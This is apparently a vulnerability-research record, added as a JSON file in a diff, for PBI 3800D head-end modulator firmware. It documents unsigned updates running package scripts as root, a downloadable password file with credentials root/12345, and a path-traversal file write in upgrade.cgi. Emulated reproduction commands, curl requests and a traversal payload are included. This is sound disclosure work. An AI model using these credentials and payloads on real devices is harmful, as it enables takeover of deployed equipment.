@@ -1,0 +1,43 @@
+{
+  "id": "B04-18",
+  "vendor": "PBI",
+  "product": "3800D (DXP3800D digital head-end modulator, firmware 38DR003F / MAIN_VERSION 38PR003E PBIAPP:3E FPGA:0217 KERNEL:02 MODULES:02)",
+  "title": "PBI 3800D (DXP3800D): unsigned firmware update runs a package-supplied updater as root; Basic-auth user file downloadable without login (root/12345, DES crypt); path-traversal file write as nobody in cgi-bin/upgrade.cgi",
+  "cwe": "CWE-347 (Improper Verification of Cryptographic Signature); chain: CWE-538 (File and Directory Information Exposure), CWE-22 (Path Traversal)",
+  "cvss31": "8.8 CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H",
+  "status": "confirmed",
+  "firmware": {
+    "file": "downloads/batch_04/pbi/38DR003F.zip",
+    "sha256": "9703b6f9994c8581f798da52147f29d22dcb6f5293685b581b858078bd2ec3e5",
+    "url": "https://data.nag.wiki/PBI/Software/3800D/Single/38DR003F.zip",
+    "arch": "sh4 (Renesas SH-4, STMicroelectronics STi7105 PDK7105, vendor kernel Linux 2.6.23.17_stm23_A26-pdk7105)"
+  },
+  "screenshots": [
+    "image/1.png",
+    "image/2.png",
+    "image/3.png",
+    "image/4_emulation.png",
+    "image/5_emulation.png"
+  ],
+  "emulation": {
+    "level": "full_system",
+    "status": "partially_confirmed",
+    "arch": "sh4 (Renesas SH-4 little-endian, glibc, ELF32 LSB; vendor kernel 2.6.23 for STi7105 does not start on QEMU r2d, replacement kernel 5.15.18 used)",
+    "command": "[Level 1] bash poc/emu/reproduce.sh <scratch>  ->  qemu-system-sh4 -name B04-18-SH4-poc -machine r2d -m 64M -accel tcg -no-reboot -display none -monitor none -serial file:out/scif0.log -serial file:out/console.log -kernel emu/kernel/zImage -initrd emu/guest-poc.cpio.gz -append 'console=ttySC1,115200 noiotrap rootfstype=ramfs rdinit=/init panic=-1 loglevel=7' -netdev user,id=lan,restrict=on,ipv6=off,net=10.10.70.0/24,host=10.10.70.2,hostfwd=tcp:127.0.0.1:40035-10.10.70.48:80 -device rtl8139,netdev=lan,addr=02,mac=52:54:00:04:18:02 ; curl -q --noproxy '*' -i -sS --http1.1 --raw -H 'Host: 192.168.0.1' http://127.0.0.1:40035/.passwd ; curl ... -u root:12345 -X POST -H 'Content-Type: multipart/form-data; boundary=...' --data-binary @body_traversal.multipart http://127.0.0.1:40035/cgi-bin/upgrade.cgi ; python3 -I poc/poc_web.py http://127.0.0.1:40035 --user root --password 12345 ; [Level 2] bash poc/emu/l2_unsigned_update.sh <runtime> <vendor_tree> <scratch>  ->  bwrap --unshare-all --die-with-parent --uid 0 --gid 0 --ro-bind <jail> / --dev /dev --ro-bind /proc /proc --bind <jail>/bin /bin --bind <jail>/tmp /tmp --bind <jail>/var/ftp/pub /var/ftp/pub --chdir / -- /emu/qemu-sh4 /emu/real/bin/busybox sh /tmp/run.sh   (run.sh: sh /bin/forceupgrade)",
+    "observed": "Level 1: vendor files in the guest sha256-identical to target.tgz; httpd children nobody:nobody; GET /.passwd -> HTTP/1.1 200 OK, 19 bytes 'root:TfPLrFHU9Cqvo'; GET /.oem-passwd -> 200, 18 bytes; POST /cgi-bin/upgrade.cgi -> HTTP/1.1 401 Authorization Required, WWW-Authenticate: Basic realm=\" \" without credentials and with a wrong password (error_log: password mismatch); with root:12345 the control upload lands in /var/ftp/pub/poc_plain_3800D.tgz (nobody:nobody 0644, 57 bytes) and the filename ../../../usr/local/apache/htdocs/poc_b04_18.html creates that file (23 bytes = marker B04-18-PoC-01ba4719c80b, owner nobody) plus /tmp/poc_b04_18_tmp.txt (70 bytes), GET /poc_b04_18.html -> 200 with the marker; ../../../etc/poc_b04_18_root_owned is not created; poc_web.py exit 0; guest powered off, qemu exit 0, no QEMU process left. Level 2: vendor forceupgrade (sha256 2ccce83e2473dd9c1142082fa2b7095aafdf823f2d13c213ddf5706a406f358b) lists target/main/{forceupgrade,CB7102.bin,version} from the crafted package, replaces /bin/forceupgrade (-rwxrwxrwx, 339 bytes) and runs it: '[pkg-script] package-supplied script is running: uid=0 gid=0 ... argv0=/bin/forceupgrade'; marker /tmp/pwned_by_unsigned_package = B04-18-UNSIGNED-UPDATE-POC; vendor script exit code 1 (as its line 22 does after the package script).",
+    "screenshots": [
+      "image/4_emulation.png",
+      "image/5_emulation.png"
+    ],
+    "reason": "Each link of the chain was confirmed separately with unmodified vendor components, but the chain was not driven end to end: the IPC hand-off upgrade0.cgi -> /root/CB7102.bin -> 'forceupgrade &' was not executed (the main application stops at 'Unable to find stsys device' without the STMicro drivers), so the real flashcp/reboot step and the vendor kernel are unverified; the Level-1 guest runs a replacement kernel (TuxBoot 5.15) with Debian SH-4 libraries instead of the vendor rootfs (not contained in the archive: no /bin, /lib, /etc); Level 2 uses Debian SH-4 BusyBox as the device BusyBox, an uncompressed lab package and an x86-64 trampoline for exec/shebang (no binfmt_misc on the host); whether vsftpd accepts anonymous uploads is unknown (configuration not in the archive). The Codex base run in emulation_evidence/ (vendor kernels silent, Apache 1.3.39 boot, 401 on top_menu0.cgi) was reused for kernel/libs and cross-checked, not re-run."
+  },
+  "notes": "Static re-verification against the archive (read-only, Python/unzip/tar/capstone SH-4): upgrade.cgi uploadFile @0x4014d0 (memcmp 'filename=\"' 0x401660, strncpy 0x4016ee, strtok 0x401700/0x40172e with delimiter literal 0x401d38 = single backslash, sprintf 0x401770 with '/var/ftp/pub/%s' at 0x401d3c, fopen 'wb' 0x4017ec), main @0x4019b4; all quoted script line numbers of 3800D.tgz!target/upgrade and target.tgz!target/main/forceupgrade; uImage header CRC fields (hcrc 0xc5f5715f, dcrc 0x3e3e94b7); no hashing/signature command in the three update scripts. Verdict NO_VERIFY of the earlier analysis stands. Corrections: (1) the earlier report and the queue first_hit call the upgrade.cgi upload unauthenticated - wrong: httpd.conf:956-961 enforces Basic auth (AuthUserFile htdocs/.passwd, Require valid-user) for the whole cgi-bin directory; without credentials Apache answers 401 (also seen by Codex for top_menu0.cgi and reproduced here for upgrade.cgi). The report missed lines 956-973. (2) 'httpd runs as root' is wrong: User nobody / Group nobody (httpd.conf:250-251), so the traversal is an arbitrary write as nobody; the earlier example /var/ftp/pub/../../root/5200p.bin needs three '..' and /root is not writable by nobody. (3) The password behind htdocs/.passwd was unknown: it is 12345 (DES crypt, found with 5,928 dictionary candidates) and is printed in the vendor's upgrade note inside the ZIP; the OEM hash was not attempted. (4) The 'exit code 255' claim for versionc was not reproduced (exit code 1 under qemu-sh4 with a non-device /proc/version); in any case a process exit code is never -1 and versionc itself comes from the package. (5) A first PoC attempt used two '..' and got 404 (resolves to /var/usr/...); corrected to three. Environment deviation: the job runs on the Tsinghua server itself ('ssh Tsinghua' has no alias here), so everything was done directly on the server's filesystem and only report_dir was written; emulation_evidence/ (Codex) was left unchanged; _work/ deleted; no QEMU process left behind.",
+  "screenshots_sha256": {
+    "image/1.png": "3051d9d04df69c359b57a1d627bf0e1e0c7cf4c1fc0835588e3b3cdc43bfad1c",
+    "image/2.png": "439ffba44e6632f1f5eeda31d4d649cd054b640a888c7011a7178544f835e0ba",
+    "image/3.png": "5a34a98447600a82ad80dc96603480a96d68ee111b4954da989723ebf59f22a2",
+    "image/4_emulation.png": "3e75fbbc556fd1bf75ad804376edb64bd3dbc17afa28b77c609494a71fa79546",
+    "image/5_emulation.png": "8a52ed2f524b760d22ac9fd89915fea29c4f4c5f2017d666811321386d239321"
+  },
+  "readme_lines": 181
+}
